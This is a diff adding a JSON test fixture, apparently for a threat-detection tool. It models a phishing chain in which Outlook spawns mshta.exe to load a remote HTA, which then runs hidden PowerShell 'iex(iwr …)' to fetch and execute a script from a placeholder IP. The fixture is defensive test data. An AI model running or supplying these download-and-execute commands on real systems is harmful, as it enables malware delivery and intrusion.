@@ -1,0 +1,72 @@
+{
+  "id": "mal-05-mshta-phish",
+  "label": "malicious",
+  "title": "Email link launches a remote HTA",
+  "description": "From the mail client, mshta.exe is pointed at a remote HTA file, which starts PowerShell to fetch and run a script.",
+  "techniques": [
+    "T1566.002",
+    "T1218.005",
+    "T1059.001"
+  ],
+  "steps": [
+    {
+      "at": 0,
+      "kind": "foreground",
+      "image": "C:\\Program Files\\WindowsApps\\Microsoft.OutlookForWindows\\olk.exe",
+      "app": "olk.exe",
+      "title": "Inbox - Outlook"
+    },
+    {
+      "at": 0,
+      "kind": "process_start",
+      "key": "olk",
+      "parent": "explorer",
+      "image": "C:\\Program Files\\WindowsApps\\Microsoft.OutlookForWindows\\olk.exe",
+      "cmdline": "\"C:\\Program Files\\WindowsApps\\Microsoft.OutlookForWindows\\olk.exe\""
+    },
+    {
+      "at": 1,
+      "kind": "input",
+      "active_secs": 7
+    },
+    {
+      "at": 11,
+      "kind": "input",
+      "active_secs": 7
+    },
+    {
+      "at": 4,
+      "kind": "process_start",
+      "key": "hta",
+      "parent": "olk",
+      "image": "C:\\Windows\\System32\\mshta.exe",
+      "cmdline": "mshta.exe http://203.0.113.33/invoice.hta"
+    },
+    {
+      "at": 5,
+      "kind": "network",
+      "key": "hta",
+      "dest_ip": "203.0.113.33",
+      "dest_host": "203.0.113.33",
+      "dest_port": 80,
+      "proto": "tcp"
+    },
+    {
+      "at": 7,
+      "kind": "process_start",
+      "key": "ps",
+      "parent": "hta",
+      "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "cmdline": "powershell -w hidden -c iex(iwr http://203.0.113.33/s.ps1)"
+    },
+    {
+      "at": 8,
+      "kind": "network",
+      "key": "ps",
+      "dest_ip": "203.0.113.33",
+      "dest_host": "203.0.113.33",
+      "dest_port": 80,
+      "proto": "tcp"
+    }
+  ]
+}
